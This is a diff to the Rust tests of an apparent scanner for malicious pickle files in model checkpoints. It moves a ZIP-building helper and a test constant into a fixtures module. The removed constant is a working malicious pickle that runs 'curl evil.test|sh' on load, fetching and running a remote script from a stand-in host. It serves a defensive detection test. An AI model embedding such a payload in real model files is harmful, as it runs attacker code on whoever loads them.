@@ -1441,39 +1441,7 @@ mod tests {
         assert!(!rce_detected("blob.bin", b"\x7fELF\x02\x01\x01 not a pickle at all"));
     }
 
-    /// Stored (uncompressed) ZIP with a central directory, like `torch.save` writes.
-    fn stored_zip(entries: &[(&str, &[u8])]) -> Vec<u8> {
-        let (mut out, mut cd) = (Vec::new(), Vec::new());
-        for (name, data) in entries {
-            let off = out.len() as u32;
-            let (n, len) = (name.len() as u16, data.len() as u32);
-            out.extend_from_slice(b"PK\x03\x04\x14\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00");
-            out.extend_from_slice(&len.to_le_bytes());
-            out.extend_from_slice(&len.to_le_bytes());
-            out.extend_from_slice(&n.to_le_bytes());
-            out.extend_from_slice(&0u16.to_le_bytes());
-            out.extend_from_slice(name.as_bytes());
-            out.extend_from_slice(data);
-            cd.extend_from_slice(b"PK\x01\x02\x14\x00\x14\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00");
-            cd.extend_from_slice(&len.to_le_bytes());
-            cd.extend_from_slice(&len.to_le_bytes());
-            cd.extend_from_slice(&n.to_le_bytes());
-            cd.extend_from_slice(&[0u8; 12]);
-            cd.extend_from_slice(&off.to_le_bytes());
-            cd.extend_from_slice(name.as_bytes());
-        }
-        let (cd_off, cd_len, count) = (out.len() as u32, cd.len() as u32, entries.len() as u16);
-        out.extend_from_slice(&cd);
-        out.extend_from_slice(b"PK\x05\x06\x00\x00\x00\x00");
-        out.extend_from_slice(&count.to_le_bytes());
-        out.extend_from_slice(&count.to_le_bytes());
-        out.extend_from_slice(&cd_len.to_le_bytes());
-        out.extend_from_slice(&cd_off.to_le_bytes());
-        out.extend_from_slice(&0u16.to_le_bytes());
-        out
-    }
-
-    const EVIL_PICKLE: &[u8] = b"\x80\x02cposix\nsystem\nq\x00X\x11\x00\x00\x00curl evil.test|sh\x85R.";
+    use crate::fixtures::{stored_zip, EVIL_PICKLE};
 
     #[test]
     fn large_files_get_hash_and_model_checks() {
